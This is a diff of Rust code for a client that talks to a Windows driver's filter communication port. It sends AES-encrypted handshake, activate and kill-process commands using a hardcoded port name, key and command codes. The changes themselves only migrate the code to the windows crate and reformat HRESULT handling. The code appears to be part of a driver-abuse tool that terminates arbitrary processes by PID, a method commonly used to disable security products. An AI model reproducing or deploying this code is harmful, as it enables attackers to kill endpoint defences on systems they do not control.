@@ -4,7 +4,7 @@ use aes::Aes256;
 use aes::cipher::{BlockCipherEncrypt, KeyInit};
 use std::io;
 use std::path::Path;
-use windows_sys::Win32::Foundation::S_OK;
+use windows::Win32::Foundation::S_OK;
 
 const PORT_NAME: &str = "\\{39341D19-B97D-4969-ADCE-4C7E934FDF49}";
 const AES_KEY: &[u8; 32] = b"UOv&NoA&C&OkWRh%Ezp4OgRX_ke$R4QH";
@@ -62,12 +62,12 @@ impl UsafeClient {
         handshake.extend_from_slice(&0x0000000000000000u64.to_le_bytes());
 
         let cipher = aes_encrypt(&handshake);
-        let (status_hs, _) = client.send_raw_with_out(&cipher, 64);
+        let (status_hs, _) = client.send_raw_with_out_hresult(&cipher, 64);
 
         if status_hs != S_OK {
             return Err(io::Error::other(format!(
                 "Handshake failed: 0x{:08X}",
-                status_hs
+                status_hs.0 as u32
             )));
         }
         println!("[+] Handshake success");
@@ -77,12 +77,12 @@ impl UsafeClient {
         activate_cmd[0..4].copy_from_slice(&0x7576u32.to_le_bytes());
         let cipher_act = aes_encrypt(&activate_cmd);
 
-        let (status_act, _) = client.send_raw_with_out(&cipher_act, 64);
+        let (status_act, _) = client.send_raw_with_out_hresult(&cipher_act, 64);
 
         if status_act != S_OK {
             return Err(io::Error::other(format!(
                 "Activate failed: 0x{:08X}",
-                status_act
+                status_act.0 as u32
             )));
         }
         println!("[+] Activate success");
@@ -98,7 +98,7 @@ impl UsafeClient {
         kill_cmd[8..12].copy_from_slice(&0u32.to_le_bytes());
 
         let cipher = aes_encrypt(&kill_cmd);
-        let (status, _) = self.inner.send_raw_with_out(&cipher, 64);
+        let (status, _) = self.inner.send_raw_with_out_hresult(&cipher, 64);
 
         if status == S_OK {
             println!("[+] Process {} terminated", target_pid);
@@ -106,7 +106,7 @@ impl UsafeClient {
         } else {
             Err(io::Error::other(format!(
                 "Kill command failed for PID {}: 0x{:08X}",
-                target_pid, status
+                target_pid, status.0 as u32
             )))
         }
     }
